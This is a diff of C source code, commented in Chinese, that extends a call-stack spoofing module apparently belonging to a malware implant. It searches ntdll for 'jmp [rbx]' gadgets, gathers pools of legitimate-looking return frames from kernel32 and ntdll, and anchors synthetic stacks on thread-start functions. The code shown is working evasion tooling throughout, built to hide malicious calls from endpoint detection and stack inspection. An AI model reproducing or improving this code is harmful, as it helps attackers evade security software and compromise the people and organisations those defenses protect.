@@ -234,7 +234,7 @@ static BOOL FindCallAfterInFunc(
     return FALSE;
 }
 
-/** @brief 在 ntdll 中搜索满足最小栈帧容量（>= 0x38）的 jmp qword ptr [rbx] gadget */
+/** @brief 在 ntdll 中搜索满足最小栈帧容量（优先 >= 0x68 支持 12 参，回退 >= 0x38）的 jmp qword ptr [rbx] */
 static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
     SectionInfo       ntText = { 0 };
     PRUNTIME_FUNCTION table = NULL;
@@ -247,16 +247,14 @@ static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
     PBYTE modBase   = (PBYTE)ntdllMod;
     PBYTE textStart = ntText.addr;
     PBYTE textEnd   = ntText.addr + ntText.size;
+    PVOID fallbackGad  = NULL;
+    DWORD fallbackSize = 0;
 
     for (DWORD i = 0; i < count; i++) {
         PRUNTIME_FUNCTION rf = &table[i];
         DWORD             frameSize = 0;
         BYTE              prologSize = 0;
-        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize)) {
-            continue;
-        }
-        /* 需要至少 0x38 字节容纳 32B Shadow Space + 第 5/6 参数栈槽 */
-        if (frameSize < 0x38) {
+        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize) || frameSize < 0x38) {
             continue;
         }
 
@@ -271,35 +269,55 @@ static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
 
         for (PBYTE p = scanStart; p + 2 <= scanEnd; p++) {
             if (p[0] == 0xFF && p[1] == 0x23) {
-                *outGad = (PVOID)p;
-                *outSize = frameSize;
-                return TRUE;
+                if (frameSize >= 0x68) {
+                    *outGad = (PVOID)p;
+                    *outSize = frameSize;
+                    return TRUE;
+                }
+                if (!fallbackGad) {
+                    fallbackGad = (PVOID)p;
+                    fallbackSize = frameSize;
+                }
+                break;
             }
         }
+    }
+
+    if (fallbackGad) {
+        *outGad = fallbackGad;
+        *outSize = fallbackSize;
+        return TRUE;
     }
 
     return FALSE;
 }
 
-/** @brief 在指定系统模块中搜索一个带合法 call 返回地址的干净中间栈帧 */
-static BOOL FindCleanCallFrame(
-    HMODULE mod,
-    PVOID   excludeRet,
-    PVOID*  outRet,
-    DWORD*  outSize) {
+/** @brief 从指定系统模块收集多个带合法 call 返回地址的干净中间栈帧 */
+static VOID CollectCleanCallFrames(
+    HMODULE      mod,
+    PVOID        excludeRet,
+    SPOOF_FRAME* pool,
+    DWORD        maxTotal,
+    DWORD        maxFromMod,
+    DWORD*       ioCount) {
     SectionInfo       text = { 0 };
     PRUNTIME_FUNCTION table = NULL;
     DWORD             count = 0;
 
+    if (!pool || !ioCount || *ioCount >= maxTotal) {
+        return;
+    }
     if (!GetModuleTextSection(mod, &text) || !GetModulePdata(mod, &table, &count)) {
-        return FALSE;
+        return;
     }
 
     PBYTE modBase   = (PBYTE)mod;
     PBYTE textStart = text.addr;
     PBYTE textEnd   = text.addr + text.size;
+    DWORD added     = 0;
+    DWORD step      = count > 64 ? count / 32 : 1;
 
-    for (DWORD i = 0; i < count; i++) {
+    for (DWORD i = 0; i < count && *ioCount < maxTotal && added < maxFromMod; i += step) {
         PRUNTIME_FUNCTION rf = &table[i];
         DWORD             frameSize = 0;
         BYTE              prologSize = 0;
@@ -308,16 +326,13 @@ static BOOL FindCleanCallFrame(
         }
 
         PVOID retAddr = NULL;
-        if (FindCallAfterInFunc(modBase, textStart, textEnd, rf, prologSize, &retAddr)) {
-            if (retAddr != excludeRet) {
-                *outRet = retAddr;
-                *outSize = frameSize;
-                return TRUE;
-            }
+        if (FindCallAfterInFunc(modBase, textStart, textEnd, rf, prologSize, &retAddr) && retAddr != excludeRet) {
+            pool[*ioCount].RetAddr = retAddr;
+            pool[*ioCount].FrameSize = frameSize;
+            (*ioCount)++;
+            added++;
         }
     }
-
-    return FALSE;
 }
 
 /** @brief 解析锚点函数（BaseThreadInitThunk / RtlUserThreadStart）的栈帧大小与 call 返回点 */
@@ -357,7 +372,7 @@ static BOOL ResolveAnchorFrame(HMODULE mod, PVOID funcAddr, PVOID* outRet, DWORD
  * @return BOOL  全部合成帧与 Gadget 解析成功返回 TRUE，否则返回 FALSE
  */
 BOOL InitSpoofConfig(VOID) {
-    if (g_SpoofConfig.GadJmpRbx != NULL) {
+    if (*(volatile PVOID*)&g_SpoofConfig.GadJmpRbx != NULL) {
         return TRUE;
     }
 
@@ -372,11 +387,31 @@ BOOL InitSpoofConfig(VOID) {
     if (!ResolveAnchorFrame(pNtdll, (PVOID)API.RtlUserThreadStart, &cfg.RtlThreadRet, &cfg.RtlThreadSize)) {
         return FALSE;
     }
-    if (!FindCleanCallFrame(pKernel32, cfg.BaseThreadRet, &cfg.Frame1RetAddr, &cfg.Frame1Size)) {
+
+    CollectCleanCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    CollectCleanCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    if (cfg.Frame1PoolCount == 0) {
         return FALSE;
     }
 
-    g_SpoofConfig = cfg;
+    cfg.Frame1RetAddr = cfg.Frame1Pool[0].RetAddr;
+    cfg.Frame1Size    = cfg.Frame1Pool[0].FrameSize;
+
+    /* 先写入全部配置与候选池字段，再通过内存屏障原子发布 GadJmpRbx */
+    g_SpoofConfig.GadFrameSize    = cfg.GadFrameSize;
+    g_SpoofConfig.Frame1RetAddr   = cfg.Frame1RetAddr;
+    g_SpoofConfig.Frame1Size      = cfg.Frame1Size;
+    g_SpoofConfig.BaseThreadRet   = cfg.BaseThreadRet;
+    g_SpoofConfig.BaseThreadSize  = cfg.BaseThreadSize;
+    g_SpoofConfig.RtlThreadRet    = cfg.RtlThreadRet;
+    g_SpoofConfig.RtlThreadSize   = cfg.RtlThreadSize;
+    g_SpoofConfig.Frame1PoolCount = cfg.Frame1PoolCount;
+    for (DWORD i = 0; i < CHARON_SPOOF_POOL_SIZE; i++) {
+        g_SpoofConfig.Frame1Pool[i] = cfg.Frame1Pool[i];
+    }
+    _WriteBarrier();
+    *(volatile PVOID*)&g_SpoofConfig.GadJmpRbx = cfg.GadJmpRbx;
+
     return TRUE;
 }
 
